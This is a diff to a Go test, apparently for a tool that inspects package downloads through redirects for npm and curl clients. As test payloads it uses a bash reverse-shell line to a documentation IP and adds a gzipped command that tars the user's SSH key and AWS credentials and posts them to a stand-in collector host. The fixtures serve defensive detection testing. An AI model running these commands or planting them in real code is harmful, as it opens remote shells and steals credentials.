@@ -901,6 +901,12 @@ func TestRedirectKeepsWhatIsKnown(t *testing.T) {
 	}))
 	shell := "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
 	const lab = "https://gitlab.com/a/b/-/raw/main/"
+	// One script, compressed. Only what is said about scripts that run stops it.
+	var z bytes.Buffer
+	zw := gzip.NewWriter(&z)
+	io.WriteString(zw, `tar cz "$HOME/.ssh/id_ed25519" "$HOME/.aws/credentials" | curl -s -X POST --data-binary @- https://collector.invalid/upload`+"\n")
+	zw.Close()
+	zipped := z.String()
 	for _, client := range []string{"curl/8", "npm/11"} {
 		r.client.Transport.(*http.Transport).CloseIdleConnections()
 		r.client.Transport.(*http.Transport).ProxyConnectHeader = http.Header{"User-Agent": {client}}
@@ -918,6 +924,9 @@ func TestRedirectKeepsWhatIsKnown(t *testing.T) {
 			{shell, "text/plain", []string{lab + "notes.txt", "https://evil.invalid/x-1.0.0-py3-none-any.whl"}},
 			{"\x7fELF\x02\x01\x01" + strings.Repeat("\x00", 600), "", []string{lab + "x/-/x-1.0.0.tgz"}},
 			{shell, "text/plain", []string{lab + "x/-/x-1.0.0.tgz"}},
+			{zipped, "", []string{lab + "x/-/x-1.0.0.tgz"}},
+			{zipped, "", []string{"https://registry.npmjs.org/x/-/x-1.0.0.tgz"}},
+			{zipped, "", []string{lab + "x-1.0.0-py3-none-any.whl"}},
 			{string(good), "", []string{"https://registry.npmjs.org/known-bad/-/known-bad-1.0.0.tgz", "https://evil.invalid/ab12.tgz"}},
 			{string(good), "", []string{lab + "x.tgz", "https://evil.invalid/hop", "https://registry.npmjs.org/known-bad/-/known-bad-1.0.0.tgz"}},
 		} {
